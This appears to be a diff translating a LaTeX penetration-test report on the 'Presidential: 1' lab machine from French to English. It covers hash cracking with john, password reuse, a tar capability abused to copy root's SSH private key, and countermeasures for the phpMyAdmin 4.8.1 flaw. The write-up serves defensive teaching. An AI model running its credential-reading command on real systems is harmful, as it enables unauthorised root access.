-Comme le mot de passe est hashé, nous utiliserons l'outil '\textbf{john}' pour casser le hash du mot de passe admin afin de le décrypter et le voir en texte clair. Dans ce cas, un dictionnaire contenant plus de dix millions de combinaisons différentes a été utilisé et comme le mot de passe n'est pas très complexe, l'outil a mis quelques minutes à le casser et à l'exposer.
+\subsection{Cracking exposed hashed password of user admin}
+As the password is hashed, we will use the '\textbf{john}' tool to break the hash of the admin password in order to decrypt it and see it in plain text. In this case, a dictionary containing more than ten million different combinations was used and since the password is not very complex, the tool took a few minutes to crack and expose it.
 \vspace{0.2cm}
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.80\textwidth]{Images/pass-cracked.png}}
-\caption {Mot de passe décrypté en texte clair de l'utilisateur admin}
+\caption {Decrypted plain text password of user admin}
 \end{figure}
 \vspace{0.3cm}
-\newline La migration vers l'utilisateur admin a été possible grâce à la \textbf{réutilisation du même mot de passe} pour l'utilisateur admin à la fois dans la base de données et dans l'utilisateur du système. C'est une mauvaise pratique et il est recommandé d'avoir un mot de passe différent pour chaque service différent afin d'éviter les problèmes critiques comme dans ce cas.
+\newline The migration to the admin user was possible due to \textbf{reuse of the same password} for the admin user in both the database and the system user. This is bad practice and it is recommended to have a different password for each different service to avoid critical issues like in this case.
 \vspace{0.2cm}
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.80\textwidth]{Images/admin-access.png}}
-\caption {Accès au répertoire de l'utilisateur privilégié admin}
+\caption {Access to the privileged user admin directory}
 \end{figure}
 \clearpage
-\subsection{Vulnérabilité des Capacités de Permission exposant la clé SSH}
+\subsection{Permission Capabilities Vulnerability Exposing SSH Key}
 \vspace{0.3cm}
 \begin{definicion}
-Les capacités (capabilities) sous Linux sont un mécanisme de sécurité qui accorde des privilèges spécifiques à des programmes, permettant des opérations restreintes sans avoir besoin d'accorder un accès complet de superutilisateur.
+Capabilities in Linux are a security mechanism that grants specific privileges to programs, allowing restricted operations without needing to grant full root access.
 \end{definicion}
-Dans ce cas, une permission de capacité a été trouvée permettant avec l'outil tarS de visualiser tous les fichiers du système sans aucune règle ni blocage, car ils étaient effectués depuis l'utilisateur root. En exploitant cette permission, la \textbf{clé privée SSH} de l'utilisateur root a été listée avec la commande suivante :
+In this case, a capacity permission was found allowing with the tarS tool to view all files on the system without any rules or blocking, since they were carried out from the root user. By exploiting this permission, the \textbf{SSH private key} of the root user was listed with the following command:
 
 \vspace{0.3cm}
 \begin{lstlisting}[language=Bash, caption=]
@@ -570,47 +574,47 @@ tarS -cvf id_rsa.tar /root/.ssh/id_rsa
 \centering
 \setlength{\fboxrule}{1pt}
 \makebox[\textwidth]{\fbox{\includegraphics[width=0.50\paperwidth]{Images/ssh-clave.png}}}
-\caption {Clé privée SSH de l'utilisateur root}
+\caption {SSH private key of root user}
 \end{figure}
-\subsection{Accès root au système}
-Finalement, l'accès à la machine avec des privilèges de superutilisateur a été obtenu. Il est urgent de supprimer la capacité pour l'outil tarS et de trouver une alternative qui ne permette pas cette élévation de privilèges.
+\subsection{System root access}
+Eventually, access to the machine with root privileges was gained. There is an urgent need to remove the capability for the tarS tool and find an alternative that does not allow this escalation of privileges.
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \makebox[\textwidth]{\fbox{\includegraphics[width=0.60\paperwidth]{Images/flag-root.png}}}
-\caption {Obtention du flag de l'utilisateur root}
+\caption {Obtaining root user flag}
 \end{figure}
 \clearpage
-\section{Contremesures et bonnes pratiques}
+\section{Countermeasures and Best Practices}
 
-Dans le but d'éviter d'éventuelles exploitations non désirées sur le serveur exposé, les bonnes pratiques à suivre pour les différentes vulnérabilités découvertes sont énumérées ci-dessous.
+In order to avoid possible unwanted exploitation on the exposed server, the best practices to follow for the various vulnerabilities discovered are listed below.
 
-\subsection{Vulnérabilité de PhpMyAdmin 4.8.1}
-PhpMyAdmin est un outil populaire pour gérer les bases de données MySQL via une interface web. Cependant, la version 4.8.1 de PhpMyAdmin comporte des vulnérabilités connues qui peuvent permettre à un attaquant d'exécuter du code arbitraire sur le serveur web où il est hébergé.
+\subsection{Vulnerability of phpMyAdmin 4.8.1}
+phpMyAdmin is a popular tool for managing MySQL databases via a web interface. However, version 4.8.1 of phpMyAdmin has known vulnerabilities that can allow an attacker to execute arbitrary code on the web server where it is hosted.
 
-Pour corriger cette vulnérabilité, il est nécessaire de \textbf{mettre à jour} vers la version la plus récente de PhpMyAdmin (actuellement la version 5.2.1). Si pour une raison quelconque la mise à jour vers la dernière version n'est pas possible, quelques mesures peuvent être prises pour atténuer le risque d'exploitation :
+To fix this vulnerability, it is necessary to \textbf{update} to the most recent version of phpMyAdmin (currently version 5.2.1). If for some reason updating to the latest version is not possible, there are a few steps you can take to mitigate the risk of exploitation:
 \begin{itemize}
-\item Corriger le code du script '\textbf{index.php}' afin que la variable '\textbf{target}' fournie par l'utilisateur soit correctement contrôlée.
+\item Correct the code of the script '\textbf{index.php}' so that the user-supplied variable '\textbf{target}' is correctly controlled.
 \end{itemize}
 \vspace{0.3cm}
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.85\textwidth]{Images/lfi_in_code.png}}
-\caption {Paramètre cible vulnérable}
+\caption {Vulnerable target parameter}
 \end{figure}
 
 \begin{itemize}
-\item Plutôt que de permettre à l'utilisateur de spécifier n'importe quel fichier à inclure, définir une liste de fichiers autorisés et vérifier que la valeur passée au paramètre '\textbf{target}' est dans la liste avant d'inclure le fichier.
+\item Rather than allowing the user to specify any file to include, define a list of allowed files and verify that the value passed to the '\textbf{target}' parameter is in the list before including the file.
 \end{itemize}
 
-\subsection{Élévation de privilèges 'Capabilities'}
-Tout d'abord, éliminer la capacité de l'outil tarS. Pour corriger et vérifier si un service ou un outil est vulnérable à cette élévation de privilèges, vous pouvez consulter le site web suivant qui contient un moteur de recherche avec toutes les vulnérabilités possibles à ce sujet :
+\subsection{Capabilities privilege escalation}
+First, eliminate the ability of the tarS tool. To fix and check if a service or tool is vulnerable to this privilege escalation, you can visit the following website which contains a search engine with all possible vulnerabilities on this subject:
 \vspace{0.3cm}
 
 \begin{tcolorbox}[enhanced,attach boxed title to top center={yshift=-3mm,yshifttext=-1mm},
 colback=orange!5!,colframe=orange!75!black,colbacktitle=orange!80!black,
-title=URL de direction,fonttitle=\bfseries,
+title=Target URL,fonttitle=\bfseries,
 boxed title style={size=small,colframe=black!50!orange} ]
 \centering
 \href{https://gtfobins.github.io/}{\textbf{\color{black}https://gtfobins.github.io}}
@@ -618,11 +622,11 @@ boxed title style={size=small,colframe=black!50!orange} ]
 
 \clearpage
 \section{Conclusions}
-L'audit de sécurité effectué sur la machine \textbf{Présidentielle : 1} a révélé une série de vulnérabilités critiques mettant en danger l'intégrité et la confidentialité des informations hébergées sur le serveur. De la divulgation de fichiers sensibles à l'exploitation des vulnérabilités dans PhpMyAdmin, l'importance de maintenir à jour tous les composants du système et de suivre de bonnes pratiques de sécurité a été mise en évidence.
+The security audit carried out on the \textbf{Presidential: 1} machine revealed a series of critical vulnerabilities endangering the integrity and confidentiality of information hosted on the server. From disclosing sensitive files to exploiting vulnerabilities in phpMyAdmin, the importance of keeping all system components up to date and following good security practices has been highlighted.
 
-L'exploitation réussie de la vulnérabilité dans PhpMyAdmin a permis aux attaquants d'accéder au serveur et d'augmenter leurs privilèges jusqu'à l'utilisateur administrateur, compromettant ainsi l'ensemble du système. Cela souligne l'importance de mettre en place des mesures de sécurité proactives, telles que la mise à jour régulière des logiciels, la gestion appropriée des mots de passe et la surveillance continue du serveur.
+Successful exploitation of the vulnerability in phpMyAdmin allowed attackers to access the server and escalate their privileges to the administrator user, thereby compromising the entire system. This highlights the importance of implementing proactive security measures, such as regularly updating software, proper password management, and continuous server monitoring.
 
-Pour se protéger contre de futures attaques, il est fortement recommandé de mettre en œuvre les contre-mesures mentionnées précédemment et de suivre les meilleures pratiques en matière de cybersécurité. La sécurité doit être une préoccupation constante et prioritaire pour garantir la protection des actifs numériques et la continuité des activités.
+To protect against future attacks, it is strongly recommended to implement the previously mentioned countermeasures and follow cybersecurity best practices. Security must be a constant and priority concern to ensure the protection of digital assets and business continuity.
 
 \end{document}
 ```
